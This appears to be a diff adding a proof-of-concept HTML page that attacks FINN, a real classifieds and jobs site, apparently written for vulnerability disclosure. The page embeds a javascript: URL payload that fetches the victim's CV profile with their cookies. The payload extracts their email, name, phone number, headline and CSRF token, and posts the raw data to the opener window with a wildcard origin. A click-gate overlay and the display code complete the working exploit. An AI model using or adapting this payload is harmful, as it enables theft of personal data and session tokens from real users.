@@ -1,0 +1,76 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>FINN — Profile data</title>
+<style>
+  :root { --bg:#ffffff; --text:#111111; --muted:#6b7280; --line:#e5e7eb; --accent:#0b63ce; }
+  * { box-sizing:border-box; }
+  body { margin:0; background:var(--bg); color:var(--text); font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif; }
+  .wrap { max-width:860px; margin:0 auto; padding:48px 20px 80px; }
+  header { border-bottom:1px solid var(--line); padding-bottom:18px; margin-bottom:26px; }
+  h1 { font-size:22px; font-weight:600; margin:0 0 6px; letter-spacing:-.01em; }
+  .meta { color:var(--muted); font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; margin:0; }
+  .status { font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; color:var(--muted); margin:0 0 22px; }
+  table { width:100%; border-collapse:collapse; }
+  th { text-align:left; font-weight:500; color:var(--muted); width:170px; padding:10px 0; border-bottom:1px solid var(--line); vertical-align:top; }
+  td { padding:10px 0; border-bottom:1px solid var(--line); font:14px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; word-break:break-all; }
+  details { margin-top:24px; }
+  summary { cursor:pointer; color:var(--accent); font-size:14px; }
+  pre { margin:12px 0 0; padding:14px; background:#f8f9fb; border:1px solid var(--line); border-radius:6px; max-height:420px; overflow:auto; font:12px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; white-space:pre-wrap; word-break:break-all; color:#111; }
+  .gate { display:none; position:fixed; inset:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; }
+  .gate div { font-size:15px; color:var(--muted); }
+  [hidden] { display:none !important; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <h1>FINN — Profile data</h1>
+    <p class="meta">GET /job/profile/your-cv.data</p>
+  </header>
+
+  <p id="status" class="status">Opening FINN…</p>
+
+  <section id="result" hidden>
+    <table>
+      <tr><th>Email</th><td id="email"></td></tr>
+      <tr><th>First name</th><td id="first"></td></tr>
+      <tr><th>Last name</th><td id="last"></td></tr>
+      <tr><th>Phone</th><td id="phone"></td></tr>
+      <tr><th>Headline</th><td id="headline"></td></tr>
+      <tr><th>CSRF token</th><td id="csrf"></td></tr>
+    </table>
+
+    <details>
+      <summary>Raw response</summary>
+      <pre id="raw"></pre>
+    </details>
+  </section>
+</div>
+
+<div id="gate" class="gate"><div>Click to continue</div></div>
+
+<script>
+  window.POC_PAYLOAD = `javascript:(async()=>{var t=await (await fetch('https://www.finn.no/job/profile/your-cv.data',{credentials:'include',cache:'no-store'})).text();var q=String.fromCharCode(34);function g(k){var a=q+k+q+','+q;var i=t.indexOf(a);if(i<0)return null;i+=a.length;var o='';for(;i<t.length;i++){var c=t[i];if(c===String.fromCharCode(92)){o+=t[i+1];i++;}else if(c===q){break;}else{o+=c;}}return o;}var d={email:g('email'),firstName:g('firstName'),lastName:g('lastName'),phone:g('phoneNumber'),headline:g('headline'),csrfTokenLen:(g('csrfToken')||'').length,responseBytes:t.length};var w=window.opener||top.opener;if(w){w.postMessage({type:'PII',parsed:d,raw:t,url:'/job/profile/your-cv.data'},'*');}top.document.documentElement.setAttribute('data-finn-poc','pii');})();//`;
+
+  window.POC_ON_DATA = function (msg) {
+    if (msg.type !== 'PII') return;
+    var d = msg.parsed || {};
+    function set(id, v) { var el = document.getElementById(id); if (el) el.textContent = (v === null || v === undefined || v === '') ? '—' : String(v); }
+    set('email', d.email);
+    set('first', d.firstName);
+    set('last', d.lastName);
+    set('phone', d.phone);
+    set('headline', d.headline);
+    set('csrf', d.csrfTokenLen ? d.csrfTokenLen + ' chars' : '—');
+    var raw = msg.raw || '';
+    document.getElementById('raw').textContent = raw;
+    document.getElementById('result').hidden = false;
+    document.getElementById('status').textContent = 'HTTP 200 · ' + raw.length.toLocaleString() + ' bytes';
+  };
+</script>
+<script src="../exploit.js"></script>
+</body>
+</html>
